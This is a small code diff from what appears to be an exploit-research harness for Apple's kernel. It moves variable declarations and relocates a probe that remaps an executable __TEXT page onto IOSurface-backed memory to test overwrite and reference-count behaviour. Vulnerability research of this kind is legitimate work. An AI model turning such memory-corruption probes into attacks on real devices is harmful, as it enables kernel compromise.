@@ -2186,8 +2186,11 @@ typedef kern_return_t (*KPVmMapFn)(vm_map_t target_task, vm_address_t *address, 
             kern_return_t rmSrcKr = (kern_return_t)0xdead, rmSrc40Kr = (kern_return_t)0xdead, f49Kr = (kern_return_t)0xdead;
             kern_return_t rmSrcCpKr = (kern_return_t)0xdead, rmSrc40CpKr = (kern_return_t)0xdead;
             kern_return_t rmBigAllocKr = (kern_return_t)0xdead, rmBigOvwKr = (kern_return_t)0xdead;
+            kern_return_t txtOvwKr = (kern_return_t)0xdead, txtCpOvwKr = (kern_return_t)0xdead;
+            kern_return_t mmOvwKr = (kern_return_t)0xdead, mmCpOvwKr = (kern_return_t)0xdead;
             uint32_t refPre = 0, refPostPerm = 0, refPostRlim = 0, refRm1 = 0, refRm16 = 0;
             uint32_t rmDstRefPre = 0, rmDstRefPost = 0, rmBigRefPre = 0, rmBigRefPost = 0;
+            uint32_t txtRefPre = 0, txtRefPost = 0;
             uint32_t anonRefPre = 0, anonRef1 = 0, anonRef16 = 0;
             int rlimRc = -1, rlimErr = 0;
             if (leakSurf) {
@@ -2367,10 +2370,8 @@ typedef kern_return_t (*KPVmMapFn)(vm_map_t target_task, vm_address_t *address, 
                             vm_deallocate(mach_task_self(), rcsCpTarget, vrSz * 2);
                         }
                         // Probe R-X __TEXT page + mmap(PROT_READ|PROT_EXEC) overwrite onto IOSurface-backed dst (helper_4234 KERN_PROTECTION_FAILURE path)
-                        kern_return_t txtOvwKr = (kern_return_t)0xdead, txtCpOvwKr = (kern_return_t)0xdead;
-                        kern_return_t mmOvwKr = (kern_return_t)0xdead, mmCpOvwKr = (kern_return_t)0xdead;
-                        uint32_t txtRefPre = 0, txtRefPost = 0;
-                        vm_address_t txtPage = ((vm_address_t)(uintptr_t)&NSObject.class) & ~(vm_address_t)(vrSz - 1);
+                        void *txtSym = dlsym(RTLD_DEFAULT, "malloc");
+                        vm_address_t txtPage = ((vm_address_t)(uintptr_t)txtSym) & ~(vm_address_t)(vrSz - 1);
                         vm_address_t txtDst = 0;
                         vm_prot_t tdC = 0, tdM = 0;
                         if (vm_remap(mach_task_self(), &txtDst, vrSz, 0, VM_FLAGS_ANYWHERE,
